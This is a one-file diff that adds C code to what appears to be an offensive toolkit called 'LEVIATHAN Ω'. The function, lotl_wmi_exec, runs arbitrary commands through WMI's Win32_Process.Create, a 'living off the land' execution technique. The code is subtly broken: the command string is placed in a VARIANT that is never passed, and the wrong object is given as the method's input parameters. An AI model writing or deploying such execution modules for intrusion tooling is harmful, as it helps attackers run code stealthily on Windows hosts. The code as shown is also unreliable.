@@ -1,1 +1,2 @@
-// LEVIATHAN Ω — lotl/wmi_exec.c
+#include "../include/leviathan.h"
+void lotl_wmi_exec(const wchar_t*cmd){CoInitializeEx(0,0);IWbemLocator*pL=0;IWbemServices*pS=0;CoCreateInstance(&CLSID_WbemLocator,0,CLSCTX_INPROC_SERVER,&IID_IWbemLocator,(void**)&pL);if(pL){pL->lpVtbl->ConnectServer(pL,L"ROOT\\CIMV2",0,0,0,0,0,0,&pS);if(pS){IWbemClassObject*pC=0;pS->lpVtbl->GetObject(pS,L"Win32_Process",0,0,&pC,0);if(pC){VARIANT v;VariantInit(&v);v.vt=VT_BSTR;v.bstrVal=SysAllocString(cmd);pS->lpVtbl->ExecMethod(pS,L"Win32_Process",L"Create",0,0,pC,0,0);VariantClear(&v);pC->lpVtbl->Release(pC);}pS->lpVtbl->Release(pS);}pL->lpVtbl->Release(pL);}CoUninitialize();}
